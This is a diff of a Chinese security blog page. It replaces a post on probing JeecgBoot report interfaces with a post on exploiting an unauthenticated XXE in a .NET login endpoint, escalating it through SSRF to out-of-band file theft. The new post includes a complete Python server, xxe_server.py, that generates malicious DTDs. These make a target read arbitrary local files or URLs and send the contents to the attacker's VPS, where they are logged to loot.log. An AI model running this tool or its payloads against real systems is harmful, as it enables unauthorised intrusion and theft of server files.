@@ -19,25 +19,25 @@
   <meta name="author" content="yangyanang">
   <meta name="keywords" content="">
   
-    <meta name="description" content="文章记录了JeecgBoot框架接口挖掘过程，通过前端代码分析发现积木报表相关接口，利用回显构造参数测试数据库连接，最终因目标数据库文件缺失导致查询报错。">
+    <meta name="description" content="在某登录接口发现未认证XXE通过报错确认DTD开启因NET限制直接读取转用SSRF外带OOB在VPS部署接收脚本成功读取任意文件并附Python服务端代码">
 <meta property="og:type" content="article">
-<meta property="og:title" content="JeecgBoot框架思路">
-<meta property="og:url" content="http://example.com/2026/10/25/JeecgBoot%E6%A1%86%E6%9E%B6%E6%80%9D%E8%B7%AF/index.html">
+<meta property="og:title" content="XXE漏洞积累">
+<meta property="og:url" content="http://example.com/2026/10/14/XXE%E6%BC%8F%E6%B4%9E%E7%A7%AF%E7%B4%AF/index.html">
 <meta property="og:site_name" content="yangyanang">
-<meta property="og:description" content="文章记录了JeecgBoot框架接口挖掘过程，通过前端代码分析发现积木报表相关接口，利用回显构造参数测试数据库连接，最终因目标数据库文件缺失导致查询报错。">
+<meta property="og:description" content="在某登录接口发现未认证XXE通过报错确认DTD开启因NET限制直接读取转用SSRF外带OOB在VPS部署接收脚本成功读取任意文件并附Python服务端代码">
 <meta property="og:locale" content="zh_CN">
-<meta property="og:image" content="http://example.com/img/JeecgBoot.png">
-<meta property="article:published_time" content="2026-10-25T08:56:25.000Z">
-<meta property="article:modified_time" content="2026-10-29T13:33:22.474Z">
+<meta property="og:image" content="http://example.com/img/XXE-SSRF-%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E8%AF%BB%E5%8F%96.png">
+<meta property="article:published_time" content="2026-10-13T16:48:22.000Z">
+<meta property="article:modified_time" content="2026-12-28T15:49:40.745Z">
 <meta property="article:author" content="yangyanang">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:image" content="http://example.com/img/JeecgBoot.png">
+<meta name="twitter:image" content="http://example.com/img/XXE-SSRF-%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E8%AF%BB%E5%8F%96.png">
   
   
     <meta name="referrer" content="no-referrer-when-downgrade">
   
   
-  <title>JeecgBoot框架思路 - yangyanang</title>
+  <title>XXE漏洞积累 - yangyanang</title>
 
   <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
 
@@ -306,7 +306,7 @@
       <div class="banner-text text-center fade-in-up">
         <div class="h2">
           
-            <span id="subtitle" data-typed-text="JeecgBoot框架思路"></span>
+            <span id="subtitle" data-typed-text="XXE漏洞积累"></span>
           
         </div>
 
@@ -317,8 +317,8 @@
     
       <span class="post-meta">
         <i class="iconfont icon-date-fill" aria-hidden="true"></i>
-        <time datetime="2026-10-25 16:56" pubdate>
-          2026年10月25日 下午
+        <time datetime="2026-10-14 00:48" pubdate>
+          2026年10月14日 凌晨
         </time>
       </span>
     
@@ -329,7 +329,7 @@
       <span class="post-meta mr-2">
         <i class="iconfont icon-chart"></i>
         
-          367 字
+          3.8k 字
         
       </span>
     
@@ -340,7 +340,7 @@
         
         
         
-          4 分钟
+          32 分钟
         
       </span>
     
@@ -379,35 +379,43 @@
       <div class="container nopadding-x-md" id="board-ctn">
         <div id="board">
           <article class="post-content mx-auto">
-            <h1 id="seo-header">JeecgBoot框架思路</h1>
+            <h1 id="seo-header">XXE漏洞积累</h1>
             
             
               <div class="markdown-body">
                 
                 <meta name="referrer" content="no-referrer" />
 
-<h2 id="jmreport-testConnection"><a href="#jmreport-testConnection" class="headerlink" title="jmreport testConnection"></a>jmreport testConnection</h2><p>看界面 JeecgBoot框架</p>
-<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261025154254714-1915143667.png" srcset="/img/loading.gif" lazyload alt="image-20261025154254826"></p>
-<p>请求包带smart_platform，f12搜索调用情况</p>
-<p>环境常量写死请求</p>
-<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261025154800973-1589312415.png" srcset="/img/loading.gif" lazyload alt="image-20261025154758626"></p>
-<p>拼接&#x2F;smart_platform&#x2F;jmreport&#x2F;list到设计页面</p>
-<p>搜索jmreport发现api.js列出了所有接口</p>
-<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261025155726996-1031045313.png" srcset="/img/loading.gif" lazyload alt="image-20261025155725937"></p>
-<p>拿接口根据响应包回显修改字段</p>
-<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261025160043987-1872055926.png" srcset="/img/loading.gif" lazyload alt="image-20261025160043085"></p>
-<p>“操作失败，Content type ‘application&#x2F;x-www-form-urlencoded;charset&#x3D;UTF-8’ not supported”</p>
-<p>出现上述结果是Spring @RequestBody经典报错，说明该接口需要json</p>
-<p>继续加参数</p>
-<p>回显数据库连接失败</p>
-<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261025160330668-948383486.png" srcset="/img/loading.gif" lazyload alt="image-20261025160329514"></p>
-<p>搜索相关字段可以发现是n day</p>
-<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261025160510852-766373354.png" srcset="/img/loading.gif" lazyload alt="image-20261025160508961"></p>
-<p>测试数据库连接</p>
-<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261025161356964-1922825732.png" srcset="/img/loading.gif" lazyload alt="image-20261025161356073"></p>
-<p>查SQL，报错，亏了，只有报错数据库名称，问AI原因：对方数据库.ibd不见了</p>
-<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261025161924683-309470744.png" srcset="/img/loading.gif" lazyload alt="image-20261025161923895"></p>
+<h2 id="01、未认证XXE-SSRF-任意文件读取"><a href="#01、未认证XXE-SSRF-任意文件读取" class="headerlink" title="01、未认证XXE-SSRF-任意文件读取"></a>01、未认证XXE-SSRF-任意文件读取</h2><h3 id="一、XXE入口"><a href="#一、XXE入口" class="headerlink" title="一、XXE入口"></a>一、XXE入口</h3><p>登录抓包分析 .net站点 xml语法</p>
+<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261014010128927-498963164.png" srcset="/img/loading.gif" lazyload alt="image-20261014010130688"></p>
+<p>构造报错 看异常回显 说明是直接解析 不是字符串匹配</p>
+<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261014010050359-2035429266.png" srcset="/img/loading.gif" lazyload alt="image-20261014010051973"></p>
+<p>思路</p>
+<ul>
+<li>报 <strong>XML 语法错</strong> → 有 XML 解析器 → 测 XXE；</li>
+<li>报 <strong>SQL 语法错</strong> → 有 SQL 执行 → 测注入；</li>
+<li>报 <strong>模板渲染错</strong> → 有模板引擎 → 测 SSTI；</li>
+</ul>
+<p>测试DTD是否开启 正常回显错误账密 说明 <code>&amp;x;</code>被成功替换为<code>ABC</code>的值→ 内部实体可用 → DTD 处理是开启的。</p>
+<blockquote>
+<p>如果 DTD 被禁用，你会看到类似”DTD 被禁止”的报错，或直接报错。<strong>“能解析不报错”本身就是”DTD 开着”的证据。</strong></p>
+</blockquote>
+<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261014010557835-900159641.png" srcset="/img/loading.gif" lazyload alt="image-20261014010559486"></p>
+<p>XXE文件读取 外部实体塞入属性值	<code>.net</code>的<code>XmlDocument</code>默认不允许外部实体出现在属性值里</p>
+<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261014010939248-67049280.png" srcset="/img/loading.gif" lazyload alt="image-20261014010940776"></p>
+<h3 id="二、利用SSRF外带思路"><a href="#二、利用SSRF外带思路" class="headerlink" title="二、利用SSRF外带思路"></a>二、利用SSRF外带思路</h3><p>换http:&#x2F;&#x2F;尝试外带 尝试SSRF是否能成功 返回信息 存在</p>
+<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261014011756504-865803567.png" srcset="/img/loading.gif" lazyload alt="image-20261014011757831"></p>
+<p>测试是否出网 没问题</p>
+<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261014011955463-2078271632.png" srcset="/img/loading.gif" lazyload alt="image-20261014011956949"></p>
+<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261014012008831-1541810229.png" srcset="/img/loading.gif" lazyload alt="image-20261014012010640"></p>
+<h3 id="三、VPS搭建OOB-外带信息-任意文件读取"><a href="#三、VPS搭建OOB-外带信息-任意文件读取" class="headerlink" title="三、VPS搭建OOB-&gt;外带信息-&gt;任意文件读取"></a>三、VPS搭建OOB-&gt;外带信息-&gt;任意文件读取</h3><p>写OOB接收脚本，起服务</p>
+<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261014012309767-1377397278.png" srcset="/img/loading.gif" lazyload alt="image-20261014012310763"></p>
+<p>发包读取win.ini文件	响应成功解析	VPS接收到解析的win.ini结果内容</p>
+<p><img src="https://img2024.cnblogs.com/blog/3373819/202610/3373819-20261014012838110-668846162.png" srcset="/img/loading.gif" lazyload alt="image-20261014012839430"></p>
+<h3 id="四、附件"><a href="#四、附件" class="headerlink" title="四、附件"></a>四、附件</h3><figure class="highlight vim"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs vim"><span class="hljs-keyword">python3</span> xxe_server.<span class="hljs-keyword">py</span> port ip<br></code></pre></td></tr></table></figure>
 
+<p>xxe_server.py</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br></pre></td><td class="code"><pre><code class="hljs python"><span class="hljs-comment">#!/usr/bin/env python3</span><br><span class="hljs-comment"># -*- coding: utf-8 -*-</span><br><span class="hljs-string">&quot;&quot;&quot;</span><br><span class="hljs-string">XXE OOB 接收端 (部署在攻击者/测试者自己的云服务器上)</span><br><span class="hljs-string">用法:  python3 xxe_server.py [端口] [公网IP或域名]</span><br><span class="hljs-string">默认:  端口 80, 自动探测本机公网IP失败则用 127.0.0.1(需自行替换)</span><br><span class="hljs-string"></span><br><span class="hljs-string">功能:</span><br><span class="hljs-string">  GET /evil.dtd?f=&lt;base64(路径或URL)&gt;   -&gt; 返回动态 DTD, 读取该路径/URL 并外带到 /?x=&lt;内容&gt;</span><br><span class="hljs-string">  GET /probe.txt                        -&gt; 返回一段含换行的受控内容(自测用)</span><br><span class="hljs-string">  其它任意路径                           -&gt; 记录并落盘(这就是外带数据)</span><br><span class="hljs-string"></span><br><span class="hljs-string">日志: 控制台 + loot.log</span><br><span class="hljs-string">&quot;&quot;&quot;</span><br><span class="hljs-keyword">import</span> sys, os, base64, urllib.parse, datetime, html<br><span class="hljs-keyword">from</span> http.server <span class="hljs-keyword">import</span> BaseHTTPRequestHandler, ThreadingHTTPServer<br><br>PORT = <span class="hljs-built_in">int</span>(sys.argv[<span class="hljs-number">1</span>]) <span class="hljs-keyword">if</span> <span class="hljs-built_in">len</span>(sys.argv) &gt; <span class="hljs-number">1</span> <span class="hljs-keyword">else</span> <span class="hljs-number">80</span><br>HOST = sys.argv[<span class="hljs-number">2</span>] <span class="hljs-keyword">if</span> <span class="hljs-built_in">len</span>(sys.argv) &gt; <span class="hljs-number">2</span> <span class="hljs-keyword">else</span> <span class="hljs-string">&quot;127.0.0.1&quot;</span>   <span class="hljs-comment"># 改成你的公网IP/域名</span><br><span class="hljs-keyword">if</span> PORT != <span class="hljs-number">80</span> <span class="hljs-keyword">and</span> <span class="hljs-string">&quot;:&quot;</span> <span class="hljs-keyword">not</span> <span class="hljs-keyword">in</span> HOST:<br>    HOST = <span class="hljs-string">f&quot;<span class="hljs-subst">&#123;HOST&#125;</span>:<span class="hljs-subst">&#123;PORT&#125;</span>&quot;</span><br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">log</span>(<span class="hljs-params">msg</span>):<br>    line = <span class="hljs-string">f&quot;[<span class="hljs-subst">&#123;datetime.datetime.now().isoformat(timespec=<span class="hljs-string">&#x27;seconds&#x27;</span>)&#125;</span>] <span class="hljs-subst">&#123;msg&#125;</span>&quot;</span><br>    <span class="hljs-built_in">print</span>(line, flush=<span class="hljs-literal">True</span>)<br>    <span class="hljs-keyword">with</span> <span class="hljs-built_in">open</span>(<span class="hljs-string">&quot;loot.log&quot;</span>, <span class="hljs-string">&quot;a&quot;</span>, encoding=<span class="hljs-string">&quot;utf-8&quot;</span>) <span class="hljs-keyword">as</span> f:<br>        f.write(line + <span class="hljs-string">&quot;\n&quot;</span>)<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">make_dtd</span>(<span class="hljs-params">target</span>):<br>    <span class="hljs-comment"># target: 以 http 开头按 URL 处理, 否则按 Windows 本地文件路径处理</span><br>    <span class="hljs-keyword">if</span> target.lower().startswith((<span class="hljs-string">&quot;http://&quot;</span>, <span class="hljs-string">&quot;https://&quot;</span>, <span class="hljs-string">&quot;ftp://&quot;</span>)):<br>        src = target<br>    <span class="hljs-keyword">else</span>:<br>        src = <span class="hljs-string">&quot;file:///&quot;</span> + target.replace(<span class="hljs-string">&quot;\\&quot;</span>, <span class="hljs-string">&quot;/&quot;</span>)<br>    dtd = (<br>        <span class="hljs-string">&#x27;&lt;!ENTITY % file SYSTEM &quot;&#x27;</span> + src + <span class="hljs-string">&#x27;&quot;&gt;\n&#x27;</span><br>        <span class="hljs-string">&#x27;&lt;!ENTITY % eval &quot;&lt;!ENTITY &amp;#x25; exfil SYSTEM \&#x27;http://&#x27;</span> + HOST + <span class="hljs-string">&#x27;/?x=%file;\&#x27;&gt;&quot;&gt;\n&#x27;</span><br>        <span class="hljs-string">&#x27;%eval;\n&#x27;</span><br>        <span class="hljs-string">&#x27;%exfil;\n&#x27;</span><br>    )<br>    log(<span class="hljs-string">&quot;    -&gt; DTD:\n&quot;</span> + <span class="hljs-string">&quot;&quot;</span>.join(<span class="hljs-string">&quot;       &quot;</span> + l + <span class="hljs-string">&quot;\n&quot;</span> <span class="hljs-keyword">for</span> l <span class="hljs-keyword">in</span> dtd.splitlines()))<br>    <span class="hljs-keyword">return</span> dtd<br><br><span class="hljs-keyword">class</span> <span class="hljs-title class_">H</span>(<span class="hljs-title class_ inherited__">BaseHTTPRequestHandler</span>):<br>    protocol_version = <span class="hljs-string">&quot;HTTP/1.1&quot;</span><br><br>    <span class="hljs-keyword">def</span> <span class="hljs-title function_">_send</span>(<span class="hljs-params">self, body: <span class="hljs-built_in">bytes</span>, ctype=<span class="hljs-string">&quot;text/plain; charset=utf-8&quot;</span></span>):<br>        <span class="hljs-variable language_">self</span>.send_response(<span class="hljs-number">200</span>)<br>        <span class="hljs-variable language_">self</span>.send_header(<span class="hljs-string">&quot;Content-Type&quot;</span>, ctype)<br>        <span class="hljs-variable language_">self</span>.send_header(<span class="hljs-string">&quot;Content-Length&quot;</span>, <span class="hljs-built_in">str</span>(<span class="hljs-built_in">len</span>(body)))<br>        <span class="hljs-variable language_">self</span>.end_headers()<br>        <span class="hljs-variable language_">self</span>.wfile.write(body)<br><br>    <span class="hljs-keyword">def</span> <span class="hljs-title function_">do_GET</span>(<span class="hljs-params">self</span>):<br>        raw = <span class="hljs-variable language_">self</span>.path<br>        decoded = urllib.parse.unquote(raw)<br>        log(<span class="hljs-string">f&quot;REQ <span class="hljs-subst">&#123;self.command&#125;</span> <span class="hljs-subst">&#123;raw&#125;</span>&quot;</span>)<br>        <span class="hljs-keyword">if</span> raw != decoded:<br>            log(<span class="hljs-string">f&quot;    DECODED: <span class="hljs-subst">&#123;decoded&#125;</span>&quot;</span>)<br>        <span class="hljs-comment"># 打印关键外带内容 (/?x=...)</span><br>        qs = urllib.parse.urlparse(raw).query<br>        <span class="hljs-keyword">if</span> qs:<br>            <span class="hljs-keyword">for</span> k, v <span class="hljs-keyword">in</span> urllib.parse.parse_qsl(qs):<br>                log(<span class="hljs-string">f&quot;    &gt;&gt; EXFIL [<span class="hljs-subst">&#123;k&#125;</span>] = <span class="hljs-subst">&#123;urllib.parse.unquote(v)!r&#125;</span>&quot;</span>)<br><br>        <span class="hljs-keyword">if</span> raw.startswith(<span class="hljs-string">&quot;/evil.dtd&quot;</span>):<br>            f = urllib.parse.parse_qs(urllib.parse.urlparse(raw).query).get(<span class="hljs-string">&quot;f&quot;</span>, [<span class="hljs-string">&quot;&quot;</span>])[<span class="hljs-number">0</span>]<br>            <span class="hljs-keyword">try</span>:<br>                f = f.replace(<span class="hljs-string">&quot; &quot;</span>, <span class="hljs-string">&quot;+&quot;</span>)<br>                target = base64.urlsafe_b64decode(f + <span class="hljs-string">&quot;=&quot;</span> * (-<span class="hljs-built_in">len</span>(f) % <span class="hljs-number">4</span>)).decode(<span class="hljs-string">&quot;utf-8&quot;</span>, <span class="hljs-string">&quot;replace&quot;</span>)<br>            <span class="hljs-keyword">except</span> Exception <span class="hljs-keyword">as</span> e:<br>                <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>._send(<span class="hljs-string">b&quot;bad f param&quot;</span>)<br>            log(<span class="hljs-string">f&quot;    -&gt; serving DTD for target=<span class="hljs-subst">&#123;target!r&#125;</span>&quot;</span>)<br>            <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>._send(make_dtd(target).encode(), <span class="hljs-string">&quot;text/xml&quot;</span>)<br><br>        <span class="hljs-keyword">if</span> raw.startswith(<span class="hljs-string">&quot;/probe.txt&quot;</span>):<br>            <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>._send(<span class="hljs-string">b&quot;LINE1_zz\nLINE2_zz\n&quot;</span>)<br><br>        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>._send(<span class="hljs-string">b&quot;ok&quot;</span>)<br><br>    <span class="hljs-keyword">def</span> <span class="hljs-title function_">do_POST</span>(<span class="hljs-params">self</span>):<br>        n = <span class="hljs-built_in">int</span>(<span class="hljs-variable language_">self</span>.headers.get(<span class="hljs-string">&quot;Content-Length&quot;</span>, <span class="hljs-number">0</span>) <span class="hljs-keyword">or</span> <span class="hljs-number">0</span>)<br>        body = <span class="hljs-variable language_">self</span>.rfile.read(n) <span class="hljs-keyword">if</span> n <span class="hljs-keyword">else</span> <span class="hljs-string">b&quot;&quot;</span><br>        log(<span class="hljs-string">f&quot;REQ POST <span class="hljs-subst">&#123;self.path&#125;</span> body=<span class="hljs-subst">&#123;body[:<span class="hljs-number">300</span>]!r&#125;</span>&quot;</span>)<br>        <span class="hljs-variable language_">self</span>._send(<span class="hljs-string">b&quot;ok&quot;</span>)<br><br>    <span class="hljs-keyword">def</span> <span class="hljs-title function_">log_message</span>(<span class="hljs-params">self, *a</span>):  <span class="hljs-comment"># 静音默认日志</span><br>        <span class="hljs-keyword">pass</span><br><br><span class="hljs-keyword">if</span> __name__ == <span class="hljs-string">&quot;__main__&quot;</span>:<br>    log(<span class="hljs-string">f&quot;listening on 0.0.0.0:<span class="hljs-subst">&#123;PORT&#125;</span>  (HOST for exfil URL = <span class="hljs-subst">&#123;HOST&#125;</span>)&quot;</span>)<br>    ThreadingHTTPServer((<span class="hljs-string">&quot;0.0.0.0&quot;</span>, PORT), H).serve_forever()<br><br></code></pre></td></tr></table></figure>
                 
               </div>
             
@@ -445,8 +453,8 @@
 
   <div class="license-box my-3">
     <div class="license-title">
-      <div>JeecgBoot框架思路</div>
-      <div>http://example.com/2026/10/25/JeecgBoot框架思路/</div>
+      <div>XXE漏洞积累</div>
+      <div>http://example.com/2026/10/14/XXE漏洞积累/</div>
     </div>
     <div class="license-meta">
       
@@ -458,7 +466,7 @@
       
         <div class="license-meta-item license-meta-date">
           <div>发布于</div>
-          <div>2026年10月25日</div>
+          <div>2026年10月14日</div>
         </div>
       
       
@@ -490,9 +498,9 @@
                   <article class="post-prev col-6">
                     
                     
-                      <a href="/2026/11/07/docker%E9%80%83%E9%80%B8%E6%80%BB%E7%BB%93/" title="docker逃逸总结">
+                      <a href="/2026/10/15/%E9%A6%96%E9%83%BDvlog/" title="首都vlog">
                         <i class="iconfont icon-arrowleft"></i>
-                        <span class="hidden-mobile">docker逃逸总结</span>
+                        <span class="hidden-mobile">首都vlog</span>
                         <span class="visible-mobile">上一篇</span>
                       </a>
                     
@@ -500,8 +508,8 @@
                   <article class="post-next col-6">
                     
                     
-                      <a href="/2026/10/20/JWT%E7%BB%95%E8%BF%87/" title="JWT绕过">
-                        <span class="hidden-mobile">JWT绕过</span>
+                      <a href="/2026/10/13/shiro%E5%88%A9%E7%94%A8%E9%93%BE/" title="shiro利用链">
+                        <span class="hidden-mobile">shiro利用链</span>
                         <span class="visible-mobile">下一篇</span>
                         <i class="iconfont icon-arrowright"></i>
                       </a>
@@ -521,8 +529,8 @@
     
       <script type="text/javascript">
         var disqus_config = function() {
-          this.page.url = 'http://example.com/2026/10/25/JeecgBoot%E6%A1%86%E6%9E%B6%E6%80%9D%E8%B7%AF/';
-          this.page.identifier = '/2026/10/25/JeecgBoot%E6%A1%86%E6%9E%B6%E6%80%9D%E8%B7%AF/';
+          this.page.url = 'http://example.com/2026/10/14/XXE%E6%BC%8F%E6%B4%9E%E7%A7%AF%E7%B4%AF/';
+          this.page.identifier = '/2026/10/14/XXE%E6%BC%8F%E6%B4%9E%E7%A7%AF%E7%B4%AF/';
         };
         Fluid.utils.loadComments('#disqus_thread', function() {
           var d = document, s = d.createElement('script');
